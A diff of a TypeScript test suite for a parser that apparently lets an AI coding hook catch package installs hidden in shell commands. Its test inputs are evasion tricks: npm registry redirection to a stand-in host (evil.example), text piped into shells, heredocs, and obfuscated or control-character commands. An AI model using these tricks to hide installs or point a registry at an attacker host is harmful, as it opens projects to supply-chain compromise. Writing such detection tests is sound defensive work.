@@ -1,12 +1,22 @@
 import { describe, expect, it } from "vitest";
-import { parseInstallCommand, runClaudeHook } from "../src/hook/claude.js";
+import { runClaudeHook } from "../src/hook/claude.js";
+import { parseCommand } from "../src/hook/command.js";
+import { findPowerShell } from "../src/hook/shell/powershell.js";
+import type { Shell } from "../src/hook/shell/types.js";
 import { replayFetchJson } from "../src/intel/http.js";
 import type { FetchJson } from "../src/types.js";
 
-describe("parseInstallCommand", () => {
-  const specs = (cmd: string) => parseInstallCommand(cmd).specs;
-  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns;
+const specs = async (cmd: string, shell: Shell = "bash") => (await parseCommand(cmd, shell)).specs;
+const concerns = async (cmd: string, shell: Shell = "bash") => (await parseCommand(cmd, shell)).concerns.join(" | ");
+const checked = async (cmd: string, shell: Shell = "bash") => {
+  const r = await parseCommand(cmd, shell);
+  return r.specs.includes("evil") || r.concerns.length > 0;
+};
+/** PowerShell payloads need PowerShell's own parser; without it they ask, which is checked but not exact. */
+const ps = findPowerShell() !== undefined;
+const itPs = it.skipIf(!ps);
 
+describe("parseCommand", () => {
   it.each([
     ["npm i -D a b@1", ["a", "b@1"]],
     ["pnpm add -E @x/y@2", ["@x/y@2"]],
@@ -22,9 +32,9 @@ describe("parseInstallCommand", () => {
     ["npm run build && npm test", []],
     ["npm i --save-dev=false foo", ["foo"]],
     ["npm i -SE foo", ["foo"]],
-  ])("%s", (cmd, expected) => {
-    expect(specs(cmd)).toEqual(expected);
-    expect(concerns(cmd)).toEqual([]);
+  ])("%s", async (cmd, expected) => {
+    expect(await specs(cmd)).toEqual(expected);
+    expect(await concerns(cmd)).toBe("");
   });
 
   it.each([
@@ -41,12 +51,17 @@ describe("parseInstallCommand", () => {
     ["eval npm i evil", ["evil"]],
     ["cmd /c npm i evil", ["evil"]],
     ["powershell -Command npm i evil", ["evil"]],
-    ["& npm i evil", ["evil"]],
-    ["C:\\nodejs\\npm.cmd install evil", ["evil"]],
     ["npx.cmd evil-cli", ["evil-cli"]],
     ["/usr/local/bin/npm i evil", ["evil"]],
-  ])("sees through wrappers and shell syntax: %s", (cmd, expected) => {
-    expect(specs(cmd)).toEqual(expected);
+  ])("sees through wrappers and shell syntax: %s", async (cmd, expected) => {
+    expect(await specs(cmd)).toEqual(expected);
+  });
+
+  it.each([
+    ["& npm i evil", ["evil"]],
+    ["C:\\nodejs\\npm.cmd install evil", ["evil"]],
+  ])("sees through PowerShell syntax: %s", async (cmd, expected) => {
+    expect(await specs(cmd, "powershell")).toEqual(expected);
   });
 
   it.each([
@@ -62,8 +77,8 @@ describe("parseInstallCommand", () => {
     ["npm it evil", ["evil"]],
     ["yarn global add evil", ["evil"]],
     ["yarn workspace web add evil", ["evil"]],
-  ])("skips global flags and handles subcommand forms: %s", (cmd, expected) => {
-    expect(specs(cmd)).toEqual(expected);
+  ])("skips global flags and handles subcommand forms: %s", async (cmd, expected) => {
+    expect(await specs(cmd)).toEqual(expected);
   });
 
   it.each([
@@ -76,14 +91,14 @@ describe("parseInstallCommand", () => {
     ["bun create vite", ["create-vite"]],
     ["npm init", []],
     ["npm init -y", []],
-  ])("maps init/create to the create-* package it runs: %s", (cmd, expected) => {
-    expect(specs(cmd)).toEqual(expected);
+  ])("maps init/create to the create-* package it runs: %s", async (cmd, expected) => {
+    expect(await specs(cmd)).toEqual(expected);
   });
 
-  it("npm exec reads -p/--package anywhere before --", () => {
-    expect(specs("npm exec cowsay -p evil")).toEqual(["evil"]);
-    expect(specs("npm exec --package=evil -- cowsay")).toEqual(["evil"]);
-    expect(specs("npm exec --yes -- cowsay -p not-a-package")).toEqual(["cowsay"]);
+  it("npm exec reads -p/--package anywhere before --", async () => {
+    expect(await specs("npm exec cowsay -p evil")).toEqual(["evil"]);
+    expect(await specs("npm exec --package=evil -- cowsay")).toEqual(["evil"]);
+    expect(await specs("npm exec --yes -- cowsay -p not-a-package")).toEqual(["cowsay"]);
   });
 
   it.each([
@@ -94,40 +109,42 @@ describe("parseInstallCommand", () => {
     "NPM_CONFIG_REGISTRY=https://evil.example npm i foo",
     "npm i --userconfig ./x.npmrc foo",
     "npm config set registry https://evil.example && npm i foo",
-  ])("flags a registry or config override: %s", (cmd) => {
-    expect(concerns(cmd).join(" ")).toMatch(/registry|config/);
+  ])("flags a registry or config override: %s", async (cmd) => {
+    expect(await concerns(cmd)).toMatch(/registry|config/);
   });
 
-  it("does not flag the official registry", () => {
-    expect(concerns("npm i --registry=https://registry.npmjs.org/ foo")).toEqual([]);
+  it("does not flag the official registry", async () => {
+    expect(await concerns("npm i --registry=https://registry.npmjs.org/ foo")).toBe("");
+    expect(await concerns("npm_config_registry=https://registry.npmjs.org npm i foo")).toBe("");
   });
 
-  it("flags an unrecognised flag and checks its value as a possible package", () => {
-    const r = parseInstallCommand("npm i --weird-flag maybe-pkg foo");
+  it("flags an unrecognised flag and checks its value as a possible package", async () => {
+    const r = await parseCommand("npm i --weird-flag maybe-pkg foo", "bash");
     expect(r.specs).toEqual(["maybe-pkg", "foo"]);
     expect(r.concerns.join(" ")).toContain("--weird-flag");
   });
 
-  it("flags installs whose packages come from stdin", () => {
-    expect(concerns("cat list.txt | xargs npm i").join(" ")).toContain("stdin");
+  it("flags installs whose packages come from stdin", async () => {
+    expect(await concerns("cat list.txt | xargs npm i")).toContain("stdin");
   });
 
-  it("flags an install command it cannot place, but not plain text in echo or git", () => {
-    expect(concerns("time -p npm i evil").length + specs("time -p npm i evil").length).toBeGreaterThan(0);
-    expect(concerns("echo npm i evil")).toEqual([]);
-    expect(concerns('git commit -m "npm install fix"')).toEqual([]);
-    expect(concerns("strace -f npm i evil").join(" ")).toContain("npm");
+  it("flags an install command it cannot place, but not plain text in echo or git", async () => {
+    expect(await checked("time -p npm i evil")).toBe(true);
+    expect(await concerns("echo npm i evil")).toBe("");
+    expect(await concerns('git commit -m "npm install fix"')).toBe("");
+    expect(await concerns("strace -f npm i evil")).toContain("npm");
   });
 });
 
-describe("parseInstallCommand fails closed", () => {
-  const specs = (cmd: string) => parseInstallCommand(cmd).specs;
-  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
-
-  it.each(["npm i $(cat pkgs.txt)", 'npm i "$PKG"', "npm i ${PKG}", "npm i `cat pkgs`", "npm i %PKG%", "npm i <(echo x)"])(
+describe("parseCommand fails closed", () => {
+  it.each(["npm i $(cat pkgs.txt)", 'npm i "$PKG"', "npm i ${PKG}", "npm i `cat pkgs`", "npm i <(echo x)"])(
     "asks when install arguments use shell expansion: %s",
-    (cmd) => expect(concerns(cmd)).toMatch(/expansion/),
+    async (cmd) => expect(await concerns(cmd)).toMatch(/expansion/),
   );
+
+  it("asks on cmd.exe expansion run through cmd", async () => {
+    expect(await checked("cmd /c npm i %PKG%")).toBe(true);
+  });
 
   it.each([
     ["npx npm i evil", "evil"],
@@ -136,45 +153,51 @@ describe("parseInstallCommand fails closed", () => {
     ["yarn exec npm i evil", "evil"],
     ["npm exec -- npm i evil", "evil"],
     ["npx -c 'npm i evil'", "evil"],
-  ])("follows a package manager run through a runner: %s", (cmd, pkg) => {
-    expect(specs(cmd)).toContain(pkg);
+  ])("follows a package manager run through a runner: %s", async (cmd, pkg) => {
+    expect(await specs(cmd)).toContain(pkg);
   });
 
   it.each([
     "export npm_config_registry=https://evil.example && npm i foo",
-    '$env:npm_config_registry="https://evil.example"; npm i foo',
-    '$env:NPM_CONFIG_REGISTRY = "https://evil.example"; npm i foo',
     "setx npm_config_registry https://evil.example",
     "npm set registry https://evil.example",
     "npm c set registry=https://evil.example",
     "echo registry=https://evil.example > .npmrc && npm i foo",
+  ])("asks on any registry or config redirection: %s", async (cmd) => {
+    expect(await concerns(cmd)).toMatch(/registry|config|\.npmrc/);
+  });
+
+  it.each([
+    '$env:npm_config_registry="https://evil.example"; npm i foo',
+    '$env:NPM_CONFIG_REGISTRY = "https://evil.example"; npm i foo',
     '[Environment]::SetEnvironmentVariable("npm_config_registry", "https://evil.example")',
-  ])("asks on any registry or config redirection: %s", (cmd) => {
-    expect(concerns(cmd)).toMatch(/registry|config|\.npmrc/);
+    "[IO.File]::WriteAllText('.npmrc', 'registry=https://evil.example')",
+  ])("asks on any PowerShell registry or config redirection: %s", async (cmd) => {
+    expect(await concerns(cmd, "powershell")).toMatch(/registry|config|\.npmrc|PowerShell/);
   });
 
-  it("asks whenever xargs feeds a package manager, even with visible packages", () => {
-    expect(concerns("echo evil | xargs npm i foo")).toMatch(/stdin/);
+  it("asks whenever xargs feeds a package manager, even with visible packages", async () => {
+    expect(await concerns("echo evil | xargs npm i foo")).toMatch(/stdin/);
   });
 
-  it("asks when text is piped into a shell", () => {
-    expect(concerns('echo "npm i evil" | sh')).not.toBe("");
-    expect(concerns("cat install.txt | bash")).toBe("");
+  it("asks when text is piped into a shell", async () => {
+    expect(await concerns('echo "npm i evil" | sh')).not.toBe("");
+    expect(await concerns("cat install.txt | bash")).toBe("");
   });
 
-  it("only exempts git subcommands that cannot run commands", () => {
-    expect(concerns('git -c alias.x="!npm i evil" x')).not.toBe("");
-    expect(concerns('git commit -m "npm install fix"')).toBe("");
+  it("only exempts git subcommands that cannot run commands", async () => {
+    expect(await concerns('git -c alias.x="!npm i evil" x')).not.toBe("");
+    expect(await concerns('git commit -m "npm install fix"')).toBe("");
   });
 
-  it("asks on unrecognised flag=value tokens and runner --call", () => {
-    expect(concerns("npm i --weird=x foo")).toContain("--weird");
-    expect(concerns('npx --call="npm i evil"')).toMatch(/call|shell command/);
-    expect(specs("npm --package=evil exec cowsay")).toEqual(["evil"]);
+  it("asks on unrecognised flag=value tokens and runner --call", async () => {
+    expect(await concerns("npm i --weird=x foo")).toContain("--weird");
+    expect(await concerns('npx --call="npm i evil"')).toMatch(/call|shell command/);
+    expect(await specs("npm --package=evil exec cowsay")).toEqual(["evil"]);
   });
 
-  it("re-parses when a wrapper's option value looked like the package manager", () => {
-    expect(specs("sudo -u npm pnpm add evil")).toContain("evil");
+  it("re-parses when a wrapper's option value looked like the package manager", async () => {
+    expect(await specs("sudo -u npm pnpm add evil")).toContain("evil");
   });
 
   it.each([
@@ -187,64 +210,61 @@ describe("parseInstallCommand fails closed", () => {
     ["yarn up evil", "evil"],
     ["bun update evil", "evil"],
     ["bun c vite", "create-vite"],
-  ])("covers install-like subcommand aliases: %s", (cmd, pkg) => {
-    expect(specs(cmd)).toContain(pkg);
+  ])("covers install-like subcommand aliases: %s", async (cmd, pkg) => {
+    expect(await specs(cmd)).toContain(pkg);
   });
 
-  it("asks on an unknown pnpm/yarn/bun subcommand with arguments, but not on script runs", () => {
-    expect(concerns("yarn jest src/x")).toMatch(/subcommand/);
-    expect(concerns("pnpm build")).toBe("");
-    expect(concerns("npm test")).toBe("");
-    expect(concerns("npm uninstall foo")).toBe("");
-    expect(concerns("pnpm run build --filter web")).toBe("");
+  it("asks on an unknown pnpm/yarn/bun subcommand with arguments, but not on script runs", async () => {
+    expect(await concerns("yarn jest src/x")).toMatch(/subcommand/);
+    expect(await concerns("pnpm build")).toBe("");
+    expect(await concerns("npm test")).toBe("");
+    expect(await concerns("npm uninstall foo")).toBe("");
+    expect(await concerns("pnpm run build --filter web")).toBe("");
   });
 });
 
-describe("parseInstallCommand fails closed, round 2", () => {
-  const specs = (cmd: string) => parseInstallCommand(cmd).specs;
-  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
-
-  it("treats -p before the subcommand as a boolean (npm --parseable)", () => {
-    expect(specs("npm -p i evil")).toEqual(["evil"]);
-    expect(concerns("npm --package=evil install foo")).toMatch(/package/);
+describe("parseCommand fails closed, round 2", () => {
+  it("treats -p before the subcommand as a boolean (npm --parseable)", async () => {
+    expect(await specs("npm -p i evil")).toEqual(["evil"]);
+    expect(await concerns("npm --package=evil install foo")).toMatch(/package/);
   });
 
-  it("asks on an unknown npm subcommand with arguments", () => {
-    expect(concerns("npm frobnicate evil")).toMatch(/subcommand/);
+  it("asks on an unknown npm subcommand with arguments", async () => {
+    expect(await concerns("npm frobnicate evil")).toMatch(/subcommand/);
   });
 
   it.each(["echo npm i evil | sudo sh", "echo npm i evil | /bin/bash -s", "echo npm i evil | env python3", "echo npm i evil | perl"])(
     "asks when text reaches a shell or interpreter through a pipe: %s",
-    (cmd) => expect(concerns(cmd)).toMatch(/shell|interpreter/),
+    async (cmd) => expect(await concerns(cmd)).toMatch(/shell|interpreter/),
   );
 
   it.each([
     "npm run x -- npm i evil",
     "npm explore lodash -- npm i evil",
-    "yarn node -e require('child_process').execSync('npm i evil')",
+    "yarn node -e \"require('child_process').execSync('npm i evil')\"",
     "npx some-tool npm i evil",
-  ])("asks when a script or tool is handed a package-manager command: %s", (cmd) => {
-    expect(concerns(cmd)).not.toBe("");
+  ])("asks when a script or tool is handed a package-manager command: %s", async (cmd) => {
+    expect(await concerns(cmd)).not.toBe("");
   });
 
-  it("re-parses yarn workspaces foreach", () => {
-    expect(specs("yarn workspaces foreach -A add evil")).toContain("evil");
+  it("re-parses yarn workspaces foreach", async () => {
+    expect(await specs("yarn workspaces foreach -A add evil")).toContain("evil");
   });
 
-  it.each(['n"p"m i evil', "n\\pm i evil", "np^m i evil"])("asks on an obfuscated package manager name: %s", (cmd) => {
-    expect(concerns(cmd) + specs(cmd).join(" ")).not.toBe("");
+  it.each(['n"p"m i evil', "n\\pm i evil", "cmd /c np^m i evil"])("never misses an obfuscated package manager name: %s", async (cmd) => {
+    expect(await checked(cmd)).toBe(true);
   });
 
-  it("removes interior quotes from install arguments", () => {
-    expect(specs('npm i e"vi"l')).toEqual(["evil"]);
+  it("removes interior quotes from install arguments", async () => {
+    expect(await specs('npm i e"vi"l')).toEqual(["evil"]);
   });
 
-  it("catches scoped registry config variables", () => {
-    expect(concerns("env npm_config_@acme:registry=https://evil.example npm i @acme/x")).toMatch(/registry/);
+  it("catches scoped registry config variables", async () => {
+    expect(await concerns("env npm_config_@acme:registry=https://evil.example npm i @acme/x")).toMatch(/registry/);
   });
 
-  it("does not exempt git grep, which can open a pager command", () => {
-    expect(concerns("git grep -Onpm i evil")).not.toBe("");
+  it("does not exempt git grep, which can open a pager command", async () => {
+    expect(await concerns("git grep -Onpm i evil")).not.toBe("");
   });
 });
 
@@ -316,9 +336,6 @@ describe("runClaudeHook", () => {
 });
 
 describe("final review fixes: parser", () => {
-  const specs = (cmd: string) => parseInstallCommand(cmd).specs;
-  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
-
   it.each([
     ["npm install left-pad@1.3.0 > install.log", ["left-pad@1.3.0"]],
     ["npm install left-pad@1.3.0 2>&1 | tail -5", ["left-pad@1.3.0"]],
@@ -327,67 +344,67 @@ describe("final review fixes: parser", () => {
     ["npm i left-pad # add the dep", ["left-pad"]],
     ["npm i left-pad 2>$null", ["left-pad"]],
     ["npm create vite@latest my-app -- --template react", ["create-vite@latest"]],
-  ])("ignores redirects, comments and initializer arguments: %s", (cmd, expected) => {
-    expect(specs(cmd)).toEqual(expected);
+  ])("ignores redirects, comments and initializer arguments: %s", async (cmd, expected) => {
+    expect(await specs(cmd)).toEqual(expected);
   });
 
-  it("does not raise a concern for create arguments after --", () => {
-    expect(concerns("npm create vite@latest my-app -- --template react")).toBe("");
+  it("does not raise a concern for create arguments after --", async () => {
+    expect(await concerns("npm create vite@latest my-app -- --template react")).toBe("");
   });
 
-  it("does not drop a command hidden behind a quoted #", () => {
-    expect(specs(`echo "a #" ; npm i evil`)).toEqual(["evil"]);
-    expect(specs(`echo 'x # y' && npm i evil`)).toEqual(["evil"]);
+  it("does not drop a command hidden behind a quoted #", async () => {
+    expect(await specs(`echo "a #" ; npm i evil`)).toEqual(["evil"]);
+    expect(await specs(`echo 'x # y' && npm i evil`)).toEqual(["evil"]);
   });
 
   it.each(["PM=pnpm; $PM add evil", "PM=npm && $PM install evil", "pm=npm; ${pm} i evil", "export PM=npm; sudo $PM i evil"])(
     "asks when a variable names the command: %s",
-    (cmd) => {
-      expect(concerns(cmd)).toMatch(/variable/);
+    async (cmd) => {
+      expect(await concerns(cmd)).toMatch(/variable/);
     },
   );
 
-  it("asks when npm pkg set edits dependencies before an install", () => {
-    expect(concerns("npm pkg set dependencies.evil=1.0.0 && npm install")).toMatch(/dependencies/);
-    expect(concerns("npm pkg set devDependencies.evil=1.0.0")).toMatch(/dependencies/);
-    expect(concerns("npm pkg set scripts.test=vitest")).toBe("");
+  it("asks when npm pkg set edits dependencies before an install", async () => {
+    expect(await concerns("npm pkg set dependencies.evil=1.0.0 && npm install")).toMatch(/dependencies/);
+    expect(await concerns("npm pkg set devDependencies.evil=1.0.0")).toMatch(/dependencies/);
+    expect(await concerns("npm pkg set scripts.test=vitest")).toBe("");
   });
 
-  it.each(["yarn add -C evil", "yarn add -F evil"])("does not treat yarn's boolean -C/-F as taking a value: %s", (cmd) => {
-    expect(specs(cmd)).toEqual(["evil"]);
+  it.each(["yarn add -C evil", "yarn add -F evil"])("does not treat yarn's boolean -C/-F as taking a value: %s", async (cmd) => {
+    expect(await specs(cmd)).toEqual(["evil"]);
   });
 
-  it("keeps -C and -F as value flags for pnpm and -C for npm", () => {
-    expect(specs("pnpm add -C app evil")).toEqual(["evil"]);
-    expect(specs("pnpm add -F web evil")).toEqual(["evil"]);
-    expect(specs("npm i -C app evil")).toEqual(["evil"]);
+  it("keeps -C and -F as value flags for pnpm and -C for npm", async () => {
+    expect(await specs("pnpm add -C app evil")).toEqual(["evil"]);
+    expect(await specs("pnpm add -F web evil")).toEqual(["evil"]);
+    expect(await specs("npm i -C app evil")).toEqual(["evil"]);
   });
 
   it.each([
     ["npm i a 2>&1 evil", ["a", "evil"]],
     ["npm i a &>log evil", ["a", "evil"]],
-  ])("does not split a command at the & of a redirection: %s", (cmd, expected) => {
-    expect(specs(cmd)).toEqual(expected);
+  ])("does not split a command at the & of a redirection: %s", async (cmd, expected) => {
+    expect(await specs(cmd)).toEqual(expected);
   });
 
-  it("still checks the initializer when it comes after --", () => {
-    expect(specs("npm create -- evil")).toEqual(["create-evil"]);
-    expect(specs("npm init -- @scope/app")).toEqual(["@scope/create-app"]);
+  it("still checks the initializer when it comes after --", async () => {
+    expect(await specs("npm create -- evil")).toEqual(["create-evil"]);
+    expect(await specs("npm init -- @scope/app")).toEqual(["@scope/create-app"]);
   });
 
   it.each([
     ["npm i >| log evil", ["evil"]],
     ["npm i evil 2>| log", ["evil"]],
-  ])("treats >| as a redirection, not a pipe: %s", (cmd, expected) => {
-    expect(specs(cmd)).toEqual(expected);
+  ])("treats >| as a redirection, not a pipe: %s", async (cmd, expected) => {
+    expect(await specs(cmd)).toEqual(expected);
   });
 
-  it("asks when a redirection has no target", () => {
-    expect(concerns("npm i evil >")).toMatch(/redirection/);
+  it("asks when a redirection has no target", async () => {
+    expect(await checked("npm i evil >")).toBe(true);
   });
 
-  it("does not overflow the stack on a huge command", () => {
-    expect(() => parseInstallCommand("npm i evil " + "a ".repeat(150000))).not.toThrow();
+  it("does not overflow the stack on a huge command", async () => {
+    await expect(parseCommand("npm i evil " + "a ".repeat(150000), "bash")).resolves.toBeDefined();
   });
 });
 
@@ -432,216 +449,219 @@ describe("final review fixes: hook always decides", () => {
 });
 
 describe("final review fixes, round 2: quoting and escapes never hide an install", () => {
-  const specs = (cmd: string) => parseInstallCommand(cmd).specs;
-  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
-  const checked = (cmd: string) => specs(cmd).includes("evil") || concerns(cmd) !== "";
+  it.each([[`npm i ">" evil`], [`echo hi \\>& npm i evil`], [`echo "x>"& npm i evil`], [`npm i left-pad\\ #x; npm i evil`], ["npm i left-pad # note \\\nnpm i evil"]])(
+    "still sees the install in %s",
+    async (cmd) => {
+      expect(await specs(cmd)).toContain("evil");
+    },
+  );
 
-  it.each([
-    [`npm i ">" evil`],
-    [`echo hi \\>& npm i evil`],
-    [`echo hi ^>& npm i evil`],
-    [`echo "x>"& npm i evil`],
-    [`npm i left-pad\\ #x; npm i evil`],
-    ["npm i left-pad # note \\\nnpm i evil"],
-    ["npm i left-pad <# note #> evil"],
-  ])("still sees the install in %s", (cmd) => {
-    expect(specs(cmd)).toContain("evil");
+  itPs("still sees the install behind a PowerShell block comment", async () => {
+    expect(await specs("npm i left-pad <# note #> evil", "powershell")).toContain("evil");
   });
 
-  it.each([`bash <<<"npm i evil"`, "bash <<<npm\\ i\\ evil", "sh <<EOF\nnpm i evil\nEOF"])("never stays silent on a here-string or heredoc: %s", (cmd) => {
-    expect(checked(cmd)).toBe(true);
+  it("never stays silent on cmd.exe escapes run through cmd", async () => {
+    expect(await checked("cmd /c echo hi ^>& npm i evil")).toBe(true);
+    expect(await checked("cmd /c echo hi ^> npm")).toBe(true);
   });
 
-  it("asks about a variable command behind wrapper arguments", () => {
-    expect(concerns("sudo -u root $PM i evil")).toMatch(/variable/);
+  it.each([`bash <<<"npm i evil"`, "bash <<<npm\\ i\\ evil", "sh <<EOF\nnpm i evil\nEOF"])("never stays silent on a here-string or heredoc: %s", async (cmd) => {
+    expect(await checked(cmd)).toBe(true);
   });
 
-  it("flags npm pkg set with flags first, and overrides", () => {
-    expect(concerns("npm pkg --json set dependencies.evil=1.0.0")).toMatch(/npm pkg set/);
-    expect(concerns("npm pkg set overrides.lodash=npm:evil@1")).toMatch(/npm pkg set/);
+  it("asks about a variable command behind wrapper arguments", async () => {
+    expect(await concerns("sudo -u root $PM i evil")).toMatch(/variable/);
   });
 
-  it("asks without parsing a command that is too long", () => {
-    expect(concerns("npm i " + "a".repeat(200_000))).toMatch(/too long/);
-    expect(concerns("x".repeat(200_000))).toMatch(/too long/);
+  it("flags npm pkg set with flags first, and overrides", async () => {
+    expect(await concerns("npm pkg --json set dependencies.evil=1.0.0")).toMatch(/npm pkg set/);
+    expect(await concerns("npm pkg set overrides.lodash=npm:evil@1")).toMatch(/npm pkg set/);
   });
 
-  it("scans many # characters in linear time", () => {
+  it("asks without parsing a command that is too long", async () => {
+    expect(await concerns("npm i " + "a".repeat(200_000))).toMatch(/too long/);
+    expect(await concerns("x".repeat(200_000))).toMatch(/too long/);
+  });
+
+  it("scans many # characters in linear time", async () => {
     const start = Date.now();
-    parseInstallCommand("npm i left-pad # " + "npm #".repeat(19_000));
+    await parseCommand("npm i left-pad # " + "npm #".repeat(19_000), "bash");
     expect(Date.now() - start).toBeLessThan(1000);
   });
 });
 
 describe("final review fixes, round 3", () => {
-  const specs = (cmd: string) => parseInstallCommand(cmd).specs;
-  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
-  const checked = (cmd: string) => specs(cmd).includes("evil") || concerns(cmd) !== "";
+  it.each([[`npm i left-pad &>log evil; echo "hi"`], [`bash<<<"npm i evil"`], ["${PM/x/npm} i evil"], ["n\\\npm i evil"], ["np\\\nm i evil"], ["npm i left-pad >$(npm i evil)"], ["npm pkg --workspace a set dependencies.evil=1.0.0"], ["npm i left-pad\u00a0# ; x i evil"]])(
+    "never stays silent: %s",
+    async (cmd) => {
+      expect(await checked(cmd)).toBe(true);
+    },
+  );
 
-  it.each([
-    [`npm i left-pad &>log evil; echo "hi"`],
-    [`bash<<<"npm i evil"`],
-    ["${PM/x/npm} i evil"],
-    ["n\\\npm i evil"],
-    ["np\\\nm i evil"],
-    ["npm i left-pad >$(npm i evil)"],
-    ["& $env:PM i evil"],
-    ["npm pkg --workspace a set dependencies.evil=1.0.0"],
-    ["npm i left-pad\u00a0# ; x i evil"],
-  ])("never stays silent: %s", (cmd) => {
-    expect(checked(cmd)).toBe(true);
+  itPs("asks on a PowerShell variable command", async () => {
+    expect(await concerns("& $env:PM i evil", "powershell")).toMatch(/variable/);
   });
 
-  it("asks on any over-long command", () => {
-    expect(concerns("x".repeat(200_000))).toMatch(/too long/);
+  it("asks on any over-long command", async () => {
+    expect(await concerns("x".repeat(200_000))).toMatch(/too long/);
   });
 
-  it("still allows $VAR redirect targets quietly", () => {
-    expect(concerns("npm i left-pad 2>$null")).toBe("");
-    expect(concerns("$env:CI = 'true'")).toBe("");
+  it("still allows $VAR redirect targets quietly", async () => {
+    expect(await concerns("npm i left-pad 2>$null")).toBe("");
   });
 
-  it("joins a bash line continuation without adding a space", () => {
-    expect(specs("npm i left-pad \\\n  zod")).toEqual(["left-pad", "zod"]);
+  itPs("still allows a plain PowerShell environment assignment quietly", async () => {
+    expect(await concerns("$env:CI = 'true'", "powershell")).toBe("");
+  });
+
+  it("joins a bash line continuation without adding a space", async () => {
+    expect(await specs("npm i left-pad \\\n  zod")).toEqual(["left-pad", "zod"]);
   });
 });
 
 describe("final review fixes, round 4", () => {
-  const specs = (cmd: string) => parseInstallCommand(cmd).specs;
-  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
-  const checked = (cmd: string) => specs(cmd).includes("evil") || concerns(cmd) !== "";
-
   it.each([
     // An escaped backslash (`\\`) before a newline is literal; the newline still ends the command.
-    ["echo foo\\\\\nnpm i evil"],
+    ["echo foo\\\\\nnpm i evil", "bash"],
     // A trailing backslash does not continue a comment line.
-    ["# note \\\nnpm i evil"],
+    ["# note \\\nnpm i evil", "bash"],
     // PowerShell has no backslash continuation: the second line runs.
-    ["Write-Output foo\\\nnpm i evil"],
+    ["Write-Output foo\\\nnpm i evil", "powershell"],
     // In bash a backtick before a newline opens a command substitution, not a continuation.
-    ["echo a`\nnpm i evil`"],
-  ])("never lets a line break hide an install: %j", (cmd) => {
-    expect(checked(cmd)).toBe(true);
+    ["echo a`\nnpm i evil`", "bash"],
+  ] as [string, Shell][])("never lets a line break hide an install: %j", async (cmd, shell) => {
+    expect(await checked(cmd, shell)).toBe(true);
   });
 
-  it.each([
-    ["npm i left-pad\uFEFF# ; x i evil"],
-    ["npm i left-pad # \rnpm i evil"],
-    ["npm i left-pad\u200b evil"],
-  ])("asks on invisible or stray control characters: %j", (cmd) => {
-    expect(concerns(cmd)).toMatch(/unusual whitespace/);
+  it.each([["npm i left-pad\uFEFF# ; x i evil"], ["npm i left-pad # \rnpm i evil"], ["npm i left-pad\u200b evil"]])(
+    "asks on invisible or stray control characters: %j",
+    async (cmd) => {
+      expect(await checked(cmd)).toBe(true);
+    },
+  );
+
+  it.each([[`D="npm i evil #"; $D/x`], ["HOME=/tmp/x; $HOME/bin/tool"], ["export HOME=/tmp/x && $HOME/bin/tool"], ["$X/bin/tool"]])(
+    "asks when a variable path could have been set by the command itself: %j",
+    async (cmd) => {
+      expect(await concerns(cmd)).toMatch(/variable|package manager/);
+    },
+  );
+
+  it("asks when an assignment names a package manager", async () => {
+    expect(await concerns("PM=npm make deps")).toMatch(/assigns/);
   });
 
-  it.each([
-    [`D="npm i evil #"; $D/x`],
-    ["HOME=/tmp/x; $HOME/bin/tool"],
-    ["export HOME=/tmp/x && $HOME/bin/tool"],
-    ["$X/bin/tool"],
-  ])("asks when a variable path could have been set by the command itself: %j", (cmd) => {
-    expect(concerns(cmd)).toMatch(/variable|package manager/);
+  itPs("asks when a PowerShell assignment names a package manager", async () => {
+    expect(await concerns("$env:PM = 'pnpm'", "powershell")).toMatch(/assigns/);
   });
 
-  it("asks when an assignment names a package manager", () => {
-    expect(concerns("PM=npm make deps")).toMatch(/assigns/);
-    expect(concerns("$env:PM = 'pnpm'")).toMatch(/assigns/);
-  });
-
-  it("keeps everyday commands quiet", () => {
-    expect(specs("npm i left-pad \\\n  zod")).toEqual(["left-pad", "zod"]);
-    expect(concerns("npm i left-pad \\\n  zod")).toBe("");
-    expect(concerns("npm test\r\n")).toBe("");
-    expect(concerns("NODE_ENV=test npm test")).toBe("");
-    expect(concerns(`git commit -m "PM=npm"`)).toBe("");
+  it("keeps everyday commands quiet", async () => {
+    expect(await specs("npm i left-pad \\\n  zod")).toEqual(["left-pad", "zod"]);
+    expect(await concerns("npm i left-pad \\\n  zod")).toBe("");
+    expect(await concerns("npm test\r\n")).toBe("");
+    expect(await concerns("NODE_ENV=test npm test")).toBe("");
+    expect(await concerns(`git commit -m "PM=npm"`)).toBe("");
   });
 });
 
 describe("final review fixes, round 5", () => {
-  const concerns = (cmd: string) => parseInstallCommand(cmd).concerns.join(" | ");
-
-  it.each([
-    ["npm\u0085i evil"],
-    ["npm i left-pad\u0085npm i evil"],
-    ["npm i left-pad\u0001 evil"],
-    ["npm i left-pad\u009b evil"],
-  ])("asks on NEL and other control characters: %j", (cmd) => {
-    expect(concerns(cmd)).toMatch(/unusual whitespace/);
-  });
-
-  it.each([
-    [`export H"OME"=/tmp/x; $HOME/bin/tool`],
-    ["export H\\OME=/tmp/x; $HOME/bin/tool"],
-    ["printf -v $V /tmp/x; $HOME/bin/tool"],
-    [`Set-Variable -Name ("HO"+"ME") -Value x; & $HOME/bin/tool`],
-  ])("asks when the command could set a path variable in a disguised way: %j", (cmd) => {
-    expect(concerns(cmd)).toMatch(/variable/);
-  });
-
-  it.each([[`PM="x npm" make deps`], ["PM=x\\ npm make deps"], [`$env:PM = "x pnpm"`]])(
-    "reads the whole quoted or escaped assignment value: %j",
-    (cmd) => {
-      expect(concerns(cmd)).toMatch(/assigns/);
+  it.each([["npm\u0085i evil"], ["npm i left-pad\u0085npm i evil"], ["npm i left-pad\u0001 evil"], ["npm i left-pad\u009b evil"]])(
+    "asks on NEL and other control characters: %j",
+    async (cmd) => {
+      expect(await checked(cmd)).toBe(true);
     },
   );
 
-  it("keeps everyday commands quiet", () => {
-    expect(concerns("NODE_ENV=test npm test")).toBe("");
-    expect(concerns(`MSG="hello world" node x.js`)).toBe("");
-    expect(concerns(`git commit -m "PM=npm"`)).toBe("");
